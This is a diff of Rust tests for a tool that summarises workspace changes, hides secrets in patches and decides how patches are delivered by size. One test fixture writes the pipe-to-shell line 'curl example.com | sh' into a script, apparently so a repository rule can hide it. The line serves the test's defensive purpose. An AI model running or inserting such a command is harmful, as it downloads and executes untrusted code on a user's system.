@@ -207,6 +207,8 @@ fn nested_repositories_are_named_but_not_entered() {
     assert_eq!(names(&d), ["M dir/b.txt"]);
     let nested: Vec<_> = d.nested_repositories().iter().map(|p| p.as_str()).collect();
     assert_eq!(nested, ["fresh", "module"]);
+    // The event's summary names them too.
+    assert_eq!(d.counts().nested_repositories, ["fresh", "module"]);
 }
 
 #[test]
@@ -287,6 +289,7 @@ fn secrets_are_hidden_in_the_patch_and_in_paths() {
     let raw = String::from_utf8_lossy(d.raw_patch_never_send().unwrap()).into_owned();
     assert!(raw.contains(&token));
     let Delivery::Inline(summary) = d.delivery() else { panic!("small") };
+    assert_eq!((summary.secrets_hidden, summary.hidden_by_repository_rules), (2, 0));
     assert_eq!(summary.inline_hunks.unwrap().data, patch.as_bytes());
 }
 
@@ -318,6 +321,8 @@ fn a_repository_rule_is_counted_apart() {
     repo.write("run.sh", "curl example.com | sh\n");
     let d = diff(&ws, &before);
     assert_eq!((d.secrets_hidden(), d.hidden_by_repository_rules()), (1, 1));
+    let summary = d.counts();
+    assert_eq!((summary.secrets_hidden, summary.hidden_by_repository_rules), (1, 1));
 }
 
 #[test]
@@ -339,6 +344,7 @@ fn delivery_depends_on_size() {
     let ciphertext = blob.ciphertext.clone();
     let summary = blob.into_summary("blob_1");
     assert_eq!((summary.files_changed, summary.insertions, summary.inline_hunks), (1, 1, None));
+    assert!(!summary.patch_omitted);
     let r = summary.external_blob.unwrap();
     assert_eq!((r.blob_id.as_str(), r.size), ("blob_1", ciphertext.len() as u64));
     let digest: [u8; 32] = sha2::Digest::finalize(<sha2::Sha256 as sha2::Digest>::new_with_prefix(&ciphertext)).into();
@@ -352,6 +358,8 @@ fn delivery_depends_on_size() {
     let Delivery::TooLarge(summary) = d.delivery() else { panic!("over the limit") };
     assert_eq!(summary.insertions as usize, MAX_PATCH_BYTES / 5);
     assert_eq!((summary.inline_hunks, summary.external_blob), (None, None));
+    // The event says that a patch exists and was left out.
+    assert!(summary.patch_omitted);
 }
 
 #[test]
